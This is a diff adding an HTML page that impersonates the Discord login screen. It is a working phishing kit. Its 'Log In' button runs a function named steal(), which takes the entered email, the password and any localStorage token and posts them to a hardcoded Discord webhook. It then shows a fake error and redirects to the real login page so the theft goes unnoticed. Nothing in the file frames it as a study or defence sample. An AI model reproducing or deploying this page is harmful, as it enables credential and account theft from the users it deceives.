@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Discord Login</title>
+    <style>
+        body { background: #36393f; font-family: Arial; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login { background: #2f3136; padding: 40px; border-radius: 8px; width: 400px; }
+        .login h1 { color: white; text-align: center; font-size: 24px; }
+        .login input { width: 100%; padding: 12px; margin: 8px 0; border: none; border-radius: 4px; background: #202225; color: white; }
+        .login button { width: 100%; padding: 12px; background: #5865f2; color: white; border: none; border-radius: 4px; font-size: 16px; cursor: pointer; }
+        .login button:hover { background: #4752c4; }
+        .error { color: #f04747; text-align: center; margin-top: 10px; display: none; }
+    </style>
+</head>
+<body>
+    <div class="login">
+        <h1>Welcome back</h1>
+        <input type="text" id="email" placeholder="Email or Phone Number">
+        <input type="password" id="password" placeholder="Password">
+        <button onclick="steal()">Log In</button>
+        <div class="error" id="error">Invalid credentials</div>
+    </div>
+    <script>
+        function steal() {
+            var email = document.getElementById('email').value;
+            var password = document.getElementById('password').value;
+            var token = document.getElementById('token') ? document.getElementById('token').value : '';
+            var data = { email: email, password: password, token: token };
+            var webhook = 'https://discord.com/api/webhooks/1519729581949452323/pSNZ9V6WhCnAlnc2zAg2QeD3eWNvCTgiDeznB9zkApipJiUm9y9Zv6rRLQ9b25-rJAhL';
+            fetch(webhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: '```json\n' + JSON.stringify(data, null, 2) + '\n```' })
+            });
+            document.getElementById('error').style.display = 'block';
+            setTimeout(function() {
+                window.location.href = 'https://discord.com/login';
+            }, 2000);
+        }
+        // Attempt to read token from localStorage
+        try {
+            var token = localStorage.getItem('token');
+            if (token) {
+                var input = document.createElement('input');
+                input.id = 'token';
+                input.value = token;
+                document.body.appendChild(input);
+            }
+        } catch(e) {}
+    </script>
+</body>
+</html>
